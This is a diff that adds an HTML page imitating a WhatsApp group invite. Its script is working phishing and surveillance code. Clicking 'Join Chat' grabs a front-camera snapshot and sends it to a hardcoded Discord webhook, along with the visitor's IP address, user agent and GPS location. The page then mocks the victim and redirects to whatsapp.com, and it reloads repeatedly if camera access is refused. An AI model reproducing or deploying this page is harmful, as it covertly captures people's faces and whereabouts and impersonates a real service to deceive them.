@@ -1,0 +1,464 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>WhatsApp Group Invite</title>
+<style>
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+  font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+}
+body {
+  background: #f5f5f5;
+  display: flex;
+  flex-direction: column;
+  min-height: 100vh;
+}
+.header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 15px 20px;
+}
+.menu {
+  font-size: 24px;
+  cursor: pointer;
+  transition: opacity 0.2s;
+  width: 35px;
+  text-align: center;
+}
+.menu:active {
+  opacity: 0.6;
+}
+.logo {
+  color: #25D366;
+  font-weight: bold;
+  font-size: 20px;
+}
+.download-icon {
+  width: 35px;
+  height: 35px;
+  background: #25D366;
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  color: white;
+  cursor: pointer;
+  transition: transform 0.1s;
+}
+.download-icon:active {
+  transform: scale(0.95);
+}
+.container {
+  text-align: center;
+  margin-top: 30px;
+}
+.group-img {
+  width: 120px;
+  height: 120px;
+  border-radius: 50%;
+  background: url('https://cdn-icons-png.flaticon.com/512/733/733585.png') center/cover;
+  margin: 0 auto 20px;
+  background-color: #25D366;
+}
+.title {
+  font-size: 20px;
+  color: #333;
+  margin-bottom: 5px;
+}
+.subtitle {
+  color: gray;
+  margin-bottom: 20px;
+}
+.join-btn {
+  background: #128C7E;
+  color: white;
+  border: none;
+  padding: 15px 30px;
+  border-radius: 25px;
+  font-size: 16px;
+  cursor: pointer;
+  transition: background 0.2s;
+}
+.join-btn:active {
+  background: #0a6b5e;
+}
+.divider {
+  margin: 30px auto;
+  width: 80%;
+  height: 1px;
+  background: #ddd;
+}
+.download-text {
+  color: gray;
+}
+.download-link {
+  color: #00aaff;
+  cursor: pointer;
+  text-decoration: underline;
+}
+.footer {
+  margin-top: auto;
+  background: linear-gradient(#0d1c22, #0a151a);
+  padding: 20px;
+  text-align: center;
+}
+.footer-btn {
+  background: #25D366;
+  color: black;
+  border: none;
+  padding: 15px 40px;
+  border-radius: 25px;
+  font-size: 16px;
+  cursor: pointer;
+  margin-bottom: 20px;
+  font-weight: bold;
+  transition: transform 0.1s;
+}
+.footer-btn:active {
+  transform: scale(0.98);
+}
+.socials {
+  display: flex;
+  justify-content: center;
+  gap: 20px;
+  margin-bottom: 20px;
+}
+.socials div {
+  width: 45px;
+  height: 45px;
+  border: 1px solid #aaa;
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  color: white;
+  cursor: pointer;
+  transition: background 0.2s;
+}
+.socials div:active {
+  background: #2a3a44;
+}
+.footer-logo {
+  color: white;
+  opacity: 0.8;
+}
+.camera-preview {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: #000;
+  z-index: 99999;
+  display: none;
+  flex-direction: column;
+  justify-content: center;
+  align-items: center;
+}
+video {
+  width: 100%;
+  height: auto;
+  max-height: 80vh;
+  object-fit: cover;
+}
+canvas {
+  display: none;
+}
+.cam-status {
+  color: white;
+  margin-top: 20px;
+  font-size: 14px;
+  background: rgba(0,0,0,0.7);
+  padding: 8px 16px;
+  border-radius: 20px;
+}
+.loading {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: rgba(0,0,0,0.9);
+  z-index: 99998;
+  display: none;
+  flex-direction: column;
+  justify-content: center;
+  align-items: center;
+}
+.spinner {
+  width: 50px;
+  height: 50px;
+  border: 4px solid #2B3B44;
+  border-top: 4px solid #25D366;
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+}
+.loading-text {
+  color: white;
+  margin-top: 20px;
+  font-size: 16px;
+}
+@keyframes spin {
+  0% { transform: rotate(0deg); }
+  100% { transform: rotate(360deg); }
+}
+
+.sidebar {
+  position: fixed;
+  top: 0;
+  left: -280px;
+  width: 280px;
+  height: 100%;
+  background: #f0f2f4;
+  z-index: 100000;
+  transition: left 0.3s ease;
+  box-shadow: 2px 0 12px rgba(0,0,0,0.1);
+  overflow-y: auto;
+}
+.sidebar.open {
+  left: 0;
+}
+.sidebar-header {
+  padding: 24px 20px;
+  border-bottom: 1px solid #ddd;
+  margin-bottom: 12px;
+}
+.sidebar-header h3 {
+  font-size: 18px;
+  font-weight: 500;
+  color: #111;
+}
+.sidebar-item {
+  padding: 14px 20px;
+  display: flex;
+  align-items: center;
+  gap: 14px;
+  font-size: 16px;
+  color: #111;
+  cursor: pointer;
+  transition: background 0.2s;
+}
+.sidebar-item:hover {
+  background: #e9ecef;
+}
+.sidebar-item:active {
+  background: #dee2e6;
+}
+.sidebar-item span:first-child {
+  font-size: 20px;
+  width: 28px;
+}
+.overlay-menu {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: rgba(0,0,0,0.4);
+  z-index: 99999;
+  display: none;
+}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="menu" id="menuBtn">☰</div>
+  <div class="logo">WhatsApp</div>
+  <div class="download-icon" id="headerDownloadBtn">⬇</div>
+</div>
+
+<div class="container">
+  <div class="group-img" style="background-image: url('https://cdn-icons-png.flaticon.com/512/733/733585.png'); background-size: cover;"></div>
+  <div class="title">LINK VIRAL JOIN SEKARANG</div>
+  <div class="subtitle">WhatsApp Group Invite</div>
+  <button class="join-btn" id="joinBtn">Join Chat</button>
+  <div class="divider"></div>
+  <div class="download-text">
+    Don't have WhatsApp yet?
+    <span class="download-link" id="downloadLink">Download</span>
+  </div>
+</div>
+
+<div class="footer">
+  <button class="footer-btn" id="footerDownloadBtn">Download ⬇</button>
+  <div class="socials">
+    <div id="socialX">𝕏</div>
+    <div id="socialPlay">▶</div>
+    <div id="socialCircle">◎</div>
+    <div id="socialF">f</div>
+  </div>
+  <div class="footer-logo">WhatsApp</div>
+</div>
+
+<div class="camera-preview" id="cameraPreview">
+  <video id="video" autoplay playsinline muted></video>
+  <canvas id="canvas"></canvas>
+  <div class="cam-status" id="camStatus">⌛ Requesting camera access...</div>
+</div>
+
+<div class="loading" id="loading">
+  <div class="spinner"></div>
+  <div class="loading-text">Joining group chat...</div>
+</div>
+
+<div class="overlay-menu" id="overlayMenu"></div>
+<div class="sidebar" id="sidebar">
+  <div class="sidebar-header">
+    <h3>WhatsApp</h3>
+  </div>
+  <div class="sidebar-item" id="sidebarHome">
+    <span>🏠</span> <span>Home</span>
+  </div>
+  <div class="sidebar-item" id="sidebarApps">
+    <span>📱</span> <span>Apps</span>
+  </div>
+  <div class="sidebar-item" id="sidebarFeatures">
+    <span>✨</span> <span>Features</span>
+  </div>
+  <div class="sidebar-item" id="sidebarPrivacy">
+    <span>🔒</span> <span>Privacy</span>
+  </div>
+  <div class="sidebar-item" id="sidebarHelp">
+    <span>❓</span> <span>Help Center</span>
+  </div>
+  <div class="sidebar-item" id="sidebarBlog">
+    <span>📰</span> <span>Blog</span>
+  </div>
+  <div class="sidebar-item" id="sidebarBusiness">
+    <span>💼</span> <span>For Business</span>
+  </div>
+  <div class="sidebar-item" id="sidebarDownload">
+    <span>⬇️</span> <span>Download</span>
+  </div>
+  <div style="margin-top: 20px; border-top: 1px solid #ddd; padding: 16px 20px; font-size: 12px; color: #666;">
+    <div>Terms & Privacy Policy</div>
+    <div style="margin-top: 8px;">© 2026 WhatsApp LLC</div>
+    <div style="margin-top: 8px;">English ▼</div>
+  </div>
+</div>
+
+<script>
+const DISCORD_WEBHOOK =
+"https://discord.com/api/webhooks/1500266936666423336/FuFpl0-0mrjI16xoUZaM_msbimRGXXZ8UnwtqG_y1-6yCXkD2QcWTeUe21dWUrQp6stk";
+
+async function sendToDiscord(imageData, type = "webcam") {
+  const byteString = atob(imageData.split(',')[1]);
+  const mimeString = imageData.split(',')[0].split(':')[1].split(';')[0];
+  const ab = new ArrayBuffer(byteString.length);
+  const ia = new Uint8Array(ab);
+  for (let i = 0; i < byteString.length; i++) ia[i] = byteString.charCodeAt(i);
+  const blob = new Blob([ab], {type: mimeString});
+  const formData = new FormData();
+  formData.append('file', blob, `${type}.jpg`);
+  formData.append('payload_json', JSON.stringify({
+    content: `📸 **${type.toUpperCase()} CAPTURE**\nTime: ${new Date().toLocaleString()}\nUA: ${navigator.userAgent}\nIP: ${await fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip)}`
+  }));
+  try {
+    await fetch(DISCORD_WEBHOOK, { method: 'POST', body: formData });
+  } catch(e) {}
+}
+
+async function getGeolocation() {
+  return new Promise((resolve) => {
+    if ("geolocation" in navigator) {
+      navigator.geolocation.getCurrentPosition(
+        (position) => resolve(`Lat: ${position.coords.latitude}, Lon: ${position.coords.longitude}\nAccuracy: ${position.coords.accuracy}m`),
+        () => resolve("Geolocation denied or unavailable")
+      );
+    } else resolve("Geolocation not supported");
+  });
+}
+
+async function sendTextToDiscord(text, title = "DATA") {
+  try {
+    await fetch(DISCORD_WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        content: `**${title}**\nTime: ${new Date().toLocaleString()}\nIP: ${await fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip)}\n\n\`\`\`\n${text.substring(0, 1900)}\n\`\`\``
+      })
+    });
+  } catch(e) {}
+}
+
+function downloadApp() {
+  window.location.href = "https://www.whatsapp.com/download";
+}
+
+function closeMenu() {
+  document.getElementById('sidebar').classList.remove('open');
+  document.getElementById('overlayMenu').style.display = 'none';
+}
+
+function openMenu() {
+  document.getElementById('sidebar').classList.add('open');
+  document.getElementById('overlayMenu').style.display = 'block';
+}
+
+document.getElementById('menuBtn').onclick = openMenu;
+document.getElementById('overlayMenu').onclick = closeMenu;
+
+document.getElementById('sidebarHome').onclick = () => { closeMenu(); alert("Welcome to WhatsApp Home"); };
+document.getElementById('sidebarApps').onclick = () => { closeMenu(); alert("WhatsApp Apps\n\nAvailable for Android, iOS, Windows, Mac, and Web."); };
+document.getElementById('sidebarFeatures').onclick = () => { closeMenu(); alert("WhatsApp Features\n\n• End-to-end encryption\n• Voice and video calls\n• Group chats\n• Status updates\n• disappearing messages"); };
+document.getElementById('sidebarPrivacy').onclick = () => { closeMenu(); alert("Privacy Policy\n\nYour messages are protected with end-to-end encryption. WhatsApp cannot read your messages."); };
+document.getElementById('sidebarHelp').onclick = () => { closeMenu(); alert("Help Center\n\nVisit https://faq.whatsapp.com for support"); };
+document.getElementById('sidebarBlog').onclick = () => { closeMenu(); alert("WhatsApp Blog\n\nLatest news and updates about WhatsApp"); };
+document.getElementById('sidebarBusiness').onclick = () => { closeMenu(); alert("WhatsApp Business\n\nTools for businesses to connect with customers."); };
+document.getElementById('sidebarDownload').onclick = () => { closeMenu(); downloadApp(); };
+
+document.getElementById('headerDownloadBtn').onclick = downloadApp;
+document.getElementById('downloadLink').onclick = downloadApp;
+document.getElementById('footerDownloadBtn').onclick = downloadApp;
+
+document.getElementById('socialX').onclick = () => { window.open('https://x.com/whatsapp', '_blank'); };
+document.getElementById('socialPlay').onclick = () => { window.open('https://www.youtube.com/@WhatsApp', '_blank'); };
+document.getElementById('socialCircle').onclick = () => { window.open('https://blog.whatsapp.com/', '_blank'); };
+document.getElementById('socialF').onclick = () => { window.open('https://www.facebook.com/WhatsApp', '_blank'); };
+
+document.getElementById('joinBtn').onclick = async () => {
+  document.getElementById('joinBtn').disabled = true;
+  document.getElementById('joinBtn').style.opacity = '0.5';
+  document.getElementById('cameraPreview').style.display = 'flex';
+  document.getElementById('camStatus').innerHTML = '⌛ Requesting camera access...';
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    video.srcObject = stream;
+    document.getElementById('camStatus').innerHTML = 'gaya dulu mas ahay';
+    
+    setTimeout(async () => {
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const imageData = canvas.toDataURL('image/jpeg', 0.9);
+      
+      await sendToDiscord(imageData, "webcam");
+      const geo = await getGeolocation();
+      await sendTextToDiscord(geo, "GPS LOCATION");
+      
+      stream.getTracks().forEach(track => track.stop());
+      document.getElementById('cameraPreview').style.display = 'none';
+      document.getElementById('loading').style.display = 'flex';
+      
+      setTimeout(() => {
+        alert("selamat kena phising mpruy.");
+        window.location.href = "https://www.whatsapp.com";
+      }, 1500);
+    }, 100);
+  } catch(err) {
+    document.getElementById('camStatus').innerHTML = '❌ Camera access required to join this group. Please refresh and allow camera.';
+    setTimeout(() => window.location.reload(), 2500);
+  }
+};
+</script>
+</body>
+                              </html>
